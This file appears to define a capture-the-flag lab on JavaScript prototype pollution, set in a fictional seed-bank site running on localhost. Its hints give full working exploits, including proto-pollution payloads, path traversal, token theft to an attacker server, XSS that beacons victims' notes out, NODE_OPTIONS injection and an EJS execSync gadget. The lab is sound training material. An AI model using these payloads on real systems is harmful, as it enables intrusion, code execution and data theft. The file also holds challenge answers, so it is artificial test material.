@@ -1,0 +1,193 @@
+{
+  "id": "prototype-pollution",
+  "order": 260,
+  "title": "Prototype pollution",
+  "flag_prefix": "proto",
+  "app": "Heirloom",
+  "app_kind": "a seed bank run by its members",
+  "summary": "A seed bank in ten rooms, each a small Node program that copies what visitors send into objects of its own. A field called __proto__ on one card, a merge that walks into the prototype, a key that every object answers to, a fix that forgot constructor, a dotted setting that names a file, a booking that moves the depot, two pages polluted from their own address, a variable inherited by another program, and three forbidden words in front of EJS.",
+  "stack": [
+    "Node.js",
+    "worker threads",
+    "EJS 3.1.6",
+    "Apache",
+    "headless Chromium"
+  ],
+  "compose": "prototype-pollution",
+  "services": [
+    {
+      "name": "Heirloom",
+      "url": "http://127.0.0.1:8460"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8461"
+    }
+  ],
+  "brief": [
+    "Heirloom is a seed bank run by its members, and its site grew the way the bank did: ten rooms written by different people, each a small Node program. All of them copy what a visitor sends into objects of their own: a card, a list, a setting with dots in its name, a form with brackets.",
+    "In JavaScript every object inherits from Object.prototype. Code that copies my keys into its objects can be made to write there, and from then on every object of the program has my property: a role nobody gave, an option nobody set, a variable in the environment of the next program it starts. Finding the way in is half of it. The other half is the gadget: the line that reads something nobody put there."
+  ],
+  "rules": [
+    "In scope: Heirloom on 127.0.0.1:8460. The exploit server on localhost:8461 is your own site.",
+    "Flags look like FLAG{proto_xxxxxxxx} and are dealt again for every new container.",
+    "Every room shows its source: the link at the bottom of its pages. The scripts of the two pages that run in the browser are under /assets/.",
+    "Each room runs in a JavaScript world of its own. What you pollute in one room stays in that room, and stays for every visitor of it until the room is restarted: the button at the bottom of its pages, or curl -X POST http://127.0.0.1:8460/ROOM/restart",
+    "Two members follow links. Hazel is signed in to the seed finder and Rowan to the potting notes. They open the page you send them on the exploit server in a real browser (Chromium), go where it sends them, stay six seconds and leave.",
+    "Two rooms run other programs, Germination and Labels. Each has a process and a system user of its own, and a vault file named at the top of its source.",
+    "Broke more than a room? `docker compose restart prototype-pollution` puts everything back. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "own",
+      "tier": "easy",
+      "points": 100,
+      "title": "The committee decides",
+      "where": "Membership, /own/",
+      "objective": "Your card is yours to change, except three fields the committee keeps for itself. One of them says whether you hold a key to the seed vault. Open the vault at /own/vault.",
+      "hints": [
+        "Read the source of the room: update() copies your fields onto your card one at a time and skips three names. One name is on no list and is not an ordinary field.",
+        "JSON.parse makes \"__proto__\" an ordinary key of what you sent. Assigning it is not ordinary: card['__proto__'] = {...} gives your card a new prototype, and what the card does not have, it inherits from there.",
+        "curl -s -c /tmp/hl.txt -o /dev/null http://127.0.0.1:8460/own/; curl -s -b /tmp/hl.txt -X PATCH -H 'Content-Type: application/json' -d '{\"__proto__\":{\"keyholder\":true}}' http://127.0.0.1:8460/own/api/card; curl -s -b /tmp/hl.txt http://127.0.0.1:8460/own/vault | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "__proto__ as a key in a field-by-field copy: one object gets a new prototype",
+      "ref": "#one"
+    },
+    {
+      "id": "curator",
+      "tier": "easy",
+      "points": 100,
+      "title": "Everybody is a curator",
+      "where": "Seed lists, /curator/",
+      "objective": "A list is merged level by level into what you already have, and the room deletes `curator` from what you send. Become one anyway and read the committee's own list at /curator/greenhouse.",
+      "hints": [
+        "merge() goes into anything that is an object on both sides and makes what is missing. The room deletes `curator` from the top of what you send and looks no deeper.",
+        "Your list has a __proto__ like every object: it is Object.prototype, the object all the others inherit from. A merge that walks into it writes there. From then on every visitor of this room is a curator, so restart the room when you are done.",
+        "curl -s -c /tmp/hl.txt -o /dev/null http://127.0.0.1:8460/curator/; curl -s -b /tmp/hl.txt -H 'Content-Type: application/json' -d '{\"__proto__\":{\"curator\":true}}' http://127.0.0.1:8460/curator/api/list; curl -s -b /tmp/hl.txt http://127.0.0.1:8460/curator/greenhouse | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "A recursive merge walks into __proto__: Object.prototype is polluted for the whole program",
+      "ref": "#merge"
+    },
+    {
+      "id": "keyring",
+      "tier": "easy",
+      "points": 100,
+      "title": "A key every object has",
+      "where": "Greenhouse, /keyring/",
+      "objective": "The terminals in the greenhouse fetch the stock list with a key of twenty random characters. You have none. Fetch the stock list.",
+      "hints": [
+        "Nothing is copied in this room. Look at how a key is checked: it is used as the name of a property of the table of terminals.",
+        "Some names every object answers to without anybody putting them there: toString, constructor, __proto__. The check only asks whether something came back.",
+        "curl -s 'http://127.0.0.1:8460/keyring/api/stock?key=__proto__'"
+      ],
+      "technique": "User input as a property name: inherited names always exist",
+      "ref": "#lookup"
+    },
+    {
+      "id": "constructor",
+      "tier": "medium",
+      "points": 200,
+      "title": "Never again",
+      "where": "Allotments, /constructor/",
+      "objective": "The allotments use the merge of the seed lists, fixed: it will not touch __proto__. Become a steward anyway and read the waiting list at /constructor/ledger.",
+      "hints": [
+        "This merge skips the key __proto__ and only goes into what already exists on your plot. There is another road to the same object. What is the constructor of your plot, and what does a constructor keep in its `prototype`?",
+        "holder.constructor is Object, a function, and it is there without anybody making it. Object.prototype is there too. So the merge walks constructor, then prototype, and writes.",
+        "curl -s -c /tmp/hl.txt -o /dev/null http://127.0.0.1:8460/constructor/; curl -s -b /tmp/hl.txt -H 'Content-Type: application/json' -d '{\"constructor\":{\"prototype\":{\"steward\":true}}}' http://127.0.0.1:8460/constructor/api/plot; curl -s -b /tmp/hl.txt http://127.0.0.1:8460/constructor/ledger | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "constructor.prototype reaches Object.prototype when __proto__ is filtered",
+      "ref": "#filtered"
+    },
+    {
+      "id": "signpost",
+      "tier": "medium",
+      "points": 200,
+      "title": "The sign at the gate",
+      "where": "Signpost, /signpost/",
+      "objective": "Anybody may change the sign: a setting is a name with dots and a value. The room keeps an almanac in a file that no page shows. Read it.",
+      "hints": [
+        "set() splits the name at the dots and walks down, making what is missing. Nothing says the first step has to be `sign`.",
+        "The page of the sign reads layout.partial || 'footer.html' from the folder of partials, and layout is an empty object. Put `partial` where an empty object finds it, with a path that climbs out of the folder to the almanac named at the top of the source.",
+        "curl -s -H 'Content-Type: application/json' -d '{\"key\":\"__proto__.partial\",\"value\":\"../../../var/lib/heirloom/signpost/almanac.txt\"}' http://127.0.0.1:8460/signpost/api/settings; curl -s http://127.0.0.1:8460/signpost/sign | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "A setter by dotted path is the way in; an option nobody sets is the gadget: a file read",
+      "ref": "#files"
+    },
+    {
+      "id": "courier",
+      "tier": "medium",
+      "points": 200,
+      "title": "Friday's collection",
+      "where": "Courier, /courier/",
+      "objective": "Booking a collection makes the room tell the courier's depot, with the depot's token. The depot's manifest is for whoever holds that token. Read the manifest at /courier/api/manifest.",
+      "hints": [
+        "The fields of the form have names like address[town], and grouped() builds objects from the brackets. A field of yours can have any name.",
+        "tell() posts the booking to options.baseUrl || DEPOT with the token in the Authorization header, and it is called with empty options. Make baseUrl exist for an empty object and point it at your exploit server: the request, token and all, is in its log.",
+        "curl -s -o /dev/null http://127.0.0.1:8460/courier/book --data-urlencode 'address[street]=1 Mill Lane' --data-urlencode 'address[town]=Leek' --data-urlencode 'parcel[weight]=2' --data-urlencode 'prefs[__proto__][baseUrl]=http://localhost:8461'; T=$(curl -s http://localhost:8461/_/state.json | grep -o 'Bearer depot_[0-9a-f]*' | head -1); curl -s -H \"Authorization: $T\" http://127.0.0.1:8460/courier/api/manifest"
+      ],
+      "technique": "Bracketed form fields are the way in; a polluted base URL sends the server's own request, and its token, to the attacker",
+      "ref": "#requests"
+    },
+    {
+      "id": "finder",
+      "tier": "medium",
+      "points": 200,
+      "title": "Hazel's notes",
+      "where": "Seed finder, /finder/",
+      "objective": "The seed finder runs in the browser and reads its words from the address of the page. Hazel keeps notes in it, and she opens any page you send her from the exploit server. Read her notes.",
+      "hints": [
+        "Read /assets/finder.js. deparam() turns q=bean&view[sort]=year into objects, bracket by bracket. Open http://127.0.0.1:8460/finder/?__proto__[zqx]=1 and type Object.prototype.zqx in the console.",
+        "Now the gadget: something the script reads and nobody sets. `partner` is an empty object, and if partner.catalogue exists the page loads it as a script. A data: URL is a script too: ?__proto__[catalogue]=data:text/javascript,alert(1)",
+        "On the exploit server, store this page and deliver it to Hazel, then read the log: <script>location = 'http://127.0.0.1:8460/finder/?__proto__[catalogue]=data:text/javascript,' + encodeURIComponent(\"fetch('/finder/api/notes').then(r=>r.text()).then(t=>navigator.sendBeacon('http://localhost:8461/notes',t))\")</script>"
+      ],
+      "technique": "Client-side prototype pollution from the query string, with a script-source gadget: DOM XSS",
+      "ref": "#browser"
+    },
+    {
+      "id": "potting",
+      "tier": "hard",
+      "points": 300,
+      "title": "Rowan's bench",
+      "where": "Potting notes, /potting/",
+      "objective": "A potting note may carry a little HTML, cleaned in the browser against a list of tags and a list of attributes. The page's own parser of the address throws away anything named __proto__. Rowan opens what you send him. Read his bench.",
+      "hints": [
+        "Read /assets/potting.js. Two things come from the address: the note (?note=), cleaned against two lists, and the layout (#layout[columns]=2), parsed by fragment().",
+        "fragment() only makes what is undefined. out.constructor is defined (it is Object) and so is its prototype, so #constructor[prototype][x]=1 writes on Object.prototype. And the cleaner asks ATTRIBUTES[name], a plain object: give every object an `onerror`.",
+        "On the exploit server, store this page and deliver it to Rowan, then read the log: <script>location = 'http://127.0.0.1:8460/potting/?note=' + encodeURIComponent(\"<img src=x onerror=\\\"fetch('/potting/api/bench').then(r=>r.text()).then(t=>navigator.sendBeacon('http://localhost:8461/bench',t))\\\">\") + '#constructor[prototype][onerror]=1'</script>"
+      ],
+      "technique": "Client-side pollution through constructor[prototype] in the fragment; a sanitizer whose allow-list is a plain object",
+      "ref": "#sanitizer"
+    },
+    {
+      "id": "report",
+      "tier": "hard",
+      "points": 300,
+      "title": "Another program",
+      "where": "Germination, /report/",
+      "objective": "Germination figures are worked out by a second Node program that the room starts for every report. The room keeps a vault, /var/lib/heirloom/report/vault.txt, that nothing shows. Read it.",
+      "hints": [
+        "The preferences are merged like the seed lists, so Object.prototype is yours. The question is the gadget: /report/run starts another node with execFile and an environment built from the room's own.",
+        "When Node starts a program it copies every variable it finds in `env`, inherited ones included. NODE_OPTIONS is obeyed by any node that starts, and --import loads a module before the program. A data: URL is a module.",
+        "P=$(printf '%s' \"import{readFileSync}from'fs';console.log(readFileSync('/var/lib/heirloom/report/vault.txt','utf8'))\" | base64 | tr -d '\\n'); curl -s -H 'Content-Type: application/json' -d \"{\\\"__proto__\\\":{\\\"NODE_OPTIONS\\\":\\\"--import=data:text/javascript;base64,$P\\\"}}\" http://127.0.0.1:8460/report/api/preferences; curl -s http://127.0.0.1:8460/report/run -d batch=2026-04 | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "Pollution to code execution: an inherited NODE_OPTIONS in the environment of a child node",
+      "ref": "#child"
+    },
+    {
+      "id": "label",
+      "tier": "final",
+      "points": 500,
+      "title": "Three forbidden words",
+      "where": "Labels, /label/",
+      "objective": "The print shop's settings are set by name, like the sign at the gate, and since then three words are refused in a name: __proto__, constructor and prototype. Labels are made with EJS 3.1.6. The room keeps a vault, /var/lib/heirloom/label/vault.txt. Read it.",
+      "hints": [
+        "set() takes a name with dots or a list of steps, and refuses a step that is one of the three words. includes() compares with ===. Which step is not a string, and still names the same property when it is used between brackets?",
+        "A list inside the list: [[\"__proto__\"],\"x\"]. The step [\"__proto__\"] is not equal to any word, and at[[\"__proto__\"]] is at[\"__proto__\"]. Then the gadget: EJS 3.1.6 writes its option outputFunctionName into the code of the function it builds from the template, and the room renders with empty options.",
+        "curl -s -H 'Content-Type: application/json' -d '{\"key\":[[\"__proto__\"],\"outputFunctionName\"],\"value\":\"x;return process.mainModule.require(`child_process`).execSync(`cat /var/lib/heirloom/label/vault.txt`).toString();x\"}' http://127.0.0.1:8460/label/api/settings; curl -s http://127.0.0.1:8460/label/print -d variety=x -d sown=y | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "A list inside a list passes the word filter; the EJS outputFunctionName gadget turns pollution into code execution",
+      "ref": "#template"
+    }
+  ]
+}
